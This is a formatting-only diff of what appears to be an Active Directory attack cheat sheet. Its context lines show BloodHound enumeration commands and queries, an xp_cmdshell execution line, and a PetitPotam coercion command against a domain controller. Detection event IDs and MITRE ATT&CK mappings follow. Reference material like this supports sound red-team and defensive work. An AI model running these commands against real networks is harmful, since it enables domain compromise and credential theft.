@@ -100,6 +100,7 @@ bloodhound-python -u <user> -p <pass> -d <domain> -ns <dc_ip> -c All
 ```
 
 Import zip into BloodHound. Key queries:
+
 - **Shortest path to DA**: `Shortest Paths to Domain Admins from Owned Principals`
 - **Kerberoastable users**: `List all Kerberoastable Accounts`
 - **AS-REP roastable**: `Find AS-REP Roastable Users`
@@ -463,6 +464,7 @@ SQL> xp_cmdshell whoami
 ```
 
 BloodHound Cypher query for SQL admin paths:
+
 ```cypher
 MATCH p1=shortestPath((u1:User)-[r1:MemberOf*1..]->(g1:Group)) MATCH p2=(u1)-[:SQLAdmin*1..]->(c:Computer) RETURN p2
 ```
@@ -699,7 +701,7 @@ python3 PetitPotam.py -u user -p pass -d domain.local <attacker_ip> <dc_ip>  # r
 Key Windows Event IDs triggered by AD attacks:
 
 | Event ID | Meaning | Attack it reveals |
-|----------|---------|-------------------|
+| ---------- | --------- | ------------------- |
 | 4624 | Successful logon | Lateral movement, PTH |
 | 4625 | Failed logon | Password spraying |
 | 4648 | Explicit credential logon | Pass-the-Hash |
@@ -718,7 +720,7 @@ Key Windows Event IDs triggered by AD attacks:
 MITRE ATT&CK primary mappings:
 
 | Phase | TTPs |
-|-------|------|
+| ------- | ------ |
 | Enumeration | T1087.002, T1069.002, T1018 |
 | Kerberos attacks | T1558.003 (Kerberoasting), T1558.004 (AS-REP), T1558.001 (Golden/Diamond), T1558.002 (Silver) |
 | Credential access | T1003.006 (DCSync), T1557.001 (LLMNR/NBT-NS), T1649 (ADCS) |
